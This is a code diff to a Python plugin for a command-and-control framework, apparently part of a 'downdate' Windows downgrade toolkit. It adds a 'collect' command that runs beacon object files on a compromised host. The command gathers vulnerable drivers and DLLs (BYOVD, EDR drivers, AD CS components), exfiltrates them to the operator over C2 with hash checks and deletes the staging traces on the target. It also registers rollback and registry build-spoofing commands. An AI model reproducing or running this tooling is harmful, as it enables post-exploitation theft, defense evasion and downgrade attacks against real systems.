+        fl = (F_COL_FIND | (F_COL_ALL if all_flag else 0) | (F_COL_LIST if list_flag else 0))
+        for pat in find_pats:
+            jobs.append((fl, pat, []))
+    if dedup_specs:
+        fl = (F_COL_ALL if all_flag else 0) | (F_COL_LIST if list_flag else 0)
+        for off in range(0, len(dedup_specs), batch_size):
+            chunk = dedup_specs[off:off + batch_size]
+            jobs.append((fl, "", [["auto", s] for s in chunk]))
+
+    batch_outdirs_used = []
+    all_records = []        # downloaded / verified / already-in-lib / failed records
+    all_skipped = []        # filtered out by --include/--exclude/--max-size/--only-ext
+    all_candidates = []     # list mode rows
+    all_manual = []         # staging paths left on target when --no-download or download failed
+    jobs_run = 0
+
+    for ji, (jflags, sbuild, bpairs) in enumerate(jobs):
+        # Isolate staging per batch when cleaning so cleanup of batch N never touches batch N+1.
+        bdir = (base_outdir + "\\b%02d" % (ji + 1)) if (clean_staging and not list_flag) else base_outdir
+        jobs_run += 1
+        label = "downdate collect" + (" --find " + sbuild if sbuild else "") + (" --all" if all_flag else "") + (" batch %d/%d" % (ji + 1, len(jobs)))
+        res = _run_bof(demon, label, CMD_COLLECT, jflags, 5, "", bdir, bpairs,
+                       sbuild=sbuild, wait=bof_wait, threaded=threaded)
+        out_text = _extract_output_text(res) if res else ""
+
+        # Safety gate: if a BOF batch did not reach state 'done' (or its outputs are missing),
+        # do NOT queue further batches onto a potentially busy implant. Report and stop cleanly.
+        if isinstance(res, dict) and str(res.get("state", "done")) in _TASK_NONTERMINAL:
+            summary_lines = ["[-] Batch %d/%d did not reach state 'done' (state=%s) — aborted remaining batches to protect session (no overlapping BOFs)." % (
+                ji + 1, len(jobs), res.get("state"))]
+            demon.ConsoleWrite(demon.CONSOLE_INFO, "\n".join(summary_lines))
+            return {"ok": False, "mode": ("list" if list_flag else "download"), "error": "batch timeout / non-terminal state",
+                    "batches_completed": ji, "records_so_far": all_records}
+        if not out_text and not isinstance(res, dict):
+            summary_lines = ["[-] Batch %d/%d returned no BOF output object — aborted remaining batches for safety." % (ji + 1, len(jobs))]
+            demon.ConsoleWrite(demon.CONSOLE_INFO, "\n".join(summary_lines))
+            return {"ok": False, "mode": ("list" if list_flag else "download"), "error": "empty BOF response",
+                    "batches_completed": ji, "records_so_far": all_records}
+
+        if list_flag:
+            cand_txt = _concat_bof_outputs(res) or out_text
+            for m in _CANDIDATE_RE.finditer(cand_txt):
+                all_candidates.append({"path": m.group(1), "bytes": int(m.group(2)), "version": m.group(3)})
+            continue
+
+        # Collect per-batch COLLECTED records; track ALL staged paths for cleanup (even filtered ones).
+        batch_collected = []
+        batch_staged_paths = []
+        col_txt = _concat_bof_outputs(res) or out_text
+        for m in _COLLECTED_RE.finditer(col_txt):
+            rec = {"staging": m.group(1), "source": m.group(2), "bytes": int(m.group(3)),
+                   "version": m.group(4).strip(), "sha256": m.group(5).lower()}
+            batch_collected.append(rec)
+            batch_staged_paths.append(rec["staging"])
+
+        # Client-side filters decide what is worth pulling over C2; rest is dropped (and cleaned on target).
+        batch_kept = []
+        for r in batch_collected:
+            sname = r["source"]
+            low_src = sname.lower()
+            ext = os.path.splitext(sname)[1].lower()
+            why = None
+            if only_exts and ext not in only_exts:
+                why = "ext filter"
+            elif includes and not any(inc in low_src for inc in includes):
+                why = "include filter"
+            elif excludes and any(exc in low_src for exc in excludes):
+                why = "exclude filter"
+            elif max_mb is not None and r["bytes"] > max_mb * 1048576:
+                why = "max-size filter (%.1f MB)" % (r["bytes"] / 1048576.0)
+            if why:
+                r2 = dict(r); r2["status"] = "skipped: " + why
+                all_skipped.append(r2)
+            else:
+                batch_kept.append(r)
+
+        if nodl:
+            for r in batch_kept:
+                r["status"] = "staged-on-target"
+                all_records.append(r)
+            all_manual.extend(r["staging"] for r in batch_kept)
+            continue
+
+        # Exfiltrate batch records over native MOP download with SHA-256 verification.
+        # Files that FAIL verification are NEVER deleted from staging on target — they are left
+        # in batch_outdir so the operator can re-run `download <staging>` once C2 finishes assembling them.
+        failed_staging_set = set()
+        for r in batch_kept:
+            outpath = r["staging"]
+            base = outpath.replace("/", "\\").split("\\")[-1]
+            want_sha = r["sha256"]
+            size_mb = r["bytes"] / 1048576.0 if r["bytes"] else 0.0
+
+            # Dedup shortcut: if --skip-existing and lib already holds verified bytes of this hash, skip download.
+            if cfg.get("skipexist") and lib_dir:
+                hit = _lib_lookup_hash(lib_dir, want_sha)
+                if hit:
+                    full_hit = os.path.join(lib_dir, hit)
+                    r["loot_path"] = ""
+                    r["lib_path"] = full_hit
+                    r["status"] = "already-in-lib (sha256 match, skipped download)"
+                    all_records.append(r)
+                    continue
+
+            ok, _data = _mop_http_task(demon.DemonID, "download", {"path": outpath}, "download " + outpath, wait=dl_timeout)
+            # Adaptive verify window: C2 chunk assembly on TS can finish AFTER task ack.
+            verify_t = min(300.0, max(30.0, size_mb * 20.0 + 30.0))
+            local_p, status = _verify_downloaded_loot(base, want_sha, timeout_s=verify_t) if want_sha else (None, "no-sha")
+            if not local_p and want_sha:
+                # One extra grace pass if HTTP timed out or file was still assembling on TS.
+                local_p, status = _verify_downloaded_loot(base, want_sha, timeout_s=30.0)
+            r["loot_path"] = local_p or ""
+            r["lib_path"] = ""
+            r["status"] = status
+            if local_p and str(status).startswith("sha256-verified"):
+                # Verified on Kali: optional copy into operator --lib library with MANIFEST.sha256.
+                if lib_dir:
+                    lp = _lib_store_file(lib_dir, local_p, want_sha, base)
+                    r["lib_path"] = lp or ""
+            if not local_p:
+                r["status"] = ("download task failed HTTP; " if not ok else "") + status
+                failed_staging_set.add(outpath)
+            all_records.append(r)
+
+        # Remove from target ONLY staged files that are verified/cached OR intentionally filtered out.
+        # Never remove staged files of failed downloads — operator can still fetch them from target.
+        to_clean_paths = [p for p in batch_staged_paths if p not in failed_staging_set]
+        if clean_staging and to_clean_paths:
+            cleaned_ok = _clean_staging_batch(demon, bdir, to_clean_paths, threaded)
+            batch_outdirs_used.append((bdir, cleaned_ok))
+
+    # Build concise operator summary + persistent reverse index in teamserver loot.
+    summary_lines = []
+    if list_flag:
+        summary_lines.append("[+] downdate collect LIST/plan: %d candidate file(s) resolved across %d BOF run(s). Nothing written to disk." % (len(all_candidates), jobs_run))
+        tot_bytes = sum(c["bytes"] for c in all_candidates)
+        summary_lines.append("    Total size on target: %.2f MB (%d bytes). Filter flags apply on download (use without --list to pull)." % (tot_bytes / 1048576.0, tot_bytes))
+        show = all_candidates
+        for c in show[:150]:
+            summary_lines.append("  %-62s %9.1f KB  %s" % (c["path"].split("\\")[-1] + " (" + c["path"] + ")", c["bytes"] / 1024.0, c["version"]))
+        if len(all_candidates) > 150:
+            summary_lines.append("  ... (+%d more candidate(s) omitted from summary)" % (len(all_candidates) - 150))
+        summary_dict = {"ok": True, "mode": "list", "candidates_count": len(all_candidates), "candidates": all_candidates}
+        demon.ConsoleWrite(demon.CONSOLE_INFO, "\n".join(summary_lines))
+        # Expose structured summary as CTX["last"] so `mop.py task` returns it directly in JSON
+        # (MOP's run_script returns CTX["last"], not Python's return value).
+        CTX["last"] = summary_dict
+        return summary_dict
+
+    ver_cnt = sum(1 for r in all_records if str(r.get("status", "")).startswith("sha256-verified") or str(r.get("status", "")).startswith("already-in-lib"))
+    skip_cnt = len(all_skipped)
+    fail_cnt = sum(1 for r in all_records if not (str(r.get("status", "")).startswith("sha256-verified") or str(r.get("status", "")).startswith("already-in-lib") or str(r.get("status", "")).startswith("staged-on-target")))
+    clean_cnt = sum(1 for _, okc in batch_outdirs_used if okc)
+
+    summary_lines.append("[+] downdate collect summary: %d BOF batch(es), %d staged file(s) seen, %d ready/verified, %d skipped by filter, %d failed/download-pending."
+                         % (jobs_run, len(all_records) + skip_cnt, ver_cnt, skip_cnt, fail_cnt))
+    if clean_staging:
+        summary_lines.append("    Target staging cleanup: %d/%d batch dir(s) cleaned after download." % (clean_cnt, len(batch_outdirs_used)))
+    if lib_dir:
+        summary_lines.append("    Local library: %s (MANIFEST.sha256 updated — verify with: sha256sum -c MANIFEST.sha256)" % lib_dir)
+    if all_skipped:
+        summary_lines.append("    Filtered out (not downloaded): %s" % ", ".join(sorted(set(r["source"].split("\\")[-1] for r in all_skipped))[:20])
+                             + (" ..." if len(set(r["source"] for r in all_skipped)) > 20 else ""))
+    for r in all_records[:160]:
+        tag = "OK" if (str(r["status"]).startswith("sha256-verified") or str(r["status"]).startswith("already-in-lib")) else r["status"]
+        dest = r.get("lib_path") or r.get("loot_path") or r["staging"]
+        summary_lines.append("  [%s] %-24s ver=%-22s %8.1f KB sha256=%s -> %s" % (
+            tag if len(tag) <= 14 else tag[:14], r["source"].split("\\")[-1], r.get("version", ""), r["bytes"] / 1024.0, r["sha256"][:12], dest))
+    if len(all_records) > 160:
+        summary_lines.append("  ... (+%d more records in downdate_reverse_index.json)" % (len(all_records) - 160))
+    demon.ConsoleWrite(demon.CONSOLE_INFO, "\n".join(summary_lines))
+
+    # Append machine-readable records to loot reverse index for offline diffing & provenance.
+    try:
+        idx_p = os.path.expanduser("~/github/maelstrom/data/loot/files/downdate_reverse_index.json")
+        idx = []
+        if os.path.isfile(idx_p):
+            try:
+                idx = json.loads(open(idx_p, encoding="utf-8").read() or "[]")
+            except Exception:
+                idx = []
+        if not isinstance(idx, list):
             idx = []
-            if os.path.isfile(idx_p):
-                idx = json.loads(open(idx_p).read() or "[]")
-                if not isinstance(idx, list):
-                    idx = []
-            for r in records:
-                r["host"] = str(getattr(demon, "Computer", "") or "")
-            idx.extend(records)
-            with open(idx_p, "w", encoding="utf-8") as fh:
-                json.dump(idx, fh, indent=2)
-        except Exception:
-            pass
-    if manual:
-        demon.ConsoleWrite(demon.CONSOLE_INFO, "Run these natively to pull remaining staged files:\n" +
-                           "\n".join("  download %s" % m for m in manual))
-    return res
+        for r in all_records:
+            r["host"] = str(getattr(demon, "Computer", "") or "")
+        idx.extend(all_records)
+        with open(idx_p, "w", encoding="utf-8") as fh:
+            json.dump(idx, fh, indent=2)
+    except Exception:
+        pass
+
+    if all_manual:
+        demon.ConsoleWrite(demon.CONSOLE_INFO, "Failed/staged files intentionally KEPT on target (retry with native `download <path>` once assembled):\n" +
+                           "\n".join("  " + m for m in all_manual[:25]))
+
+    summary_dict = {"ok": fail_cnt == 0 or ver_cnt > 0, "mode": "download", "batches": jobs_run,
+                    "verified_or_cached": ver_cnt, "skipped_filter": skip_cnt, "failed": fail_cnt,
+                    "records": all_records, "skipped": all_skipped}
+    CTX["last"] = summary_dict
+    return summary_dict
 
 
 def dd_spoof(demonID, *param):
@@ -814,9 +1399,9 @@ RegisterCommand(dd_rollback, "downdate", "rollback",
                 "Restore backed-up files via poqexec and TrustedInstaller start type (--confirm)",
                 0, "[--backup-dir DIR] [--reboot] [--reboot-timeout SEC] --confirm", "downdate rollback --confirm")
 RegisterCommand(dd_collect, "downdate", "collect",
-                "Collect vulnerable drivers/DLLs from target and pull them into teamserver loot",
-                0, "[--preset P | --file SPEC... | --find PATTERN] [--all] [--outdir DIR] [--no-download]",
-                "downdate collect --preset lpe-drivers")
+                "Collect drivers/DLLs (top100, byovd, AD CS, EDR .sys, all WinSxS versions) with SHA-256 verified downloads",
+                0, "[--preset P (repeatable, incl. top100) | --file SPEC... | --find PATTERN] [--all] [--list] [--batch-size N] [--include S] [--exclude S] [--only-ext .sys] [--max-size MB] [--lib DIR] [--skip-existing] [--no-download] [--keep-staging]",
+                "downdate collect --preset top100 --lib ./top100-lib")
 RegisterCommand(dd_spoof, "downdate", "spoof",
                 "Set or restore registry CurrentBuild/CurrentBuildNumber/UBR (cosmetic for winver/registry readers)",
                 0, "(--build NUM --ubr NUM | --restore) [--dry-run] --confirm", "downdate spoof --build 22621 --ubr 3155 --dry-run")
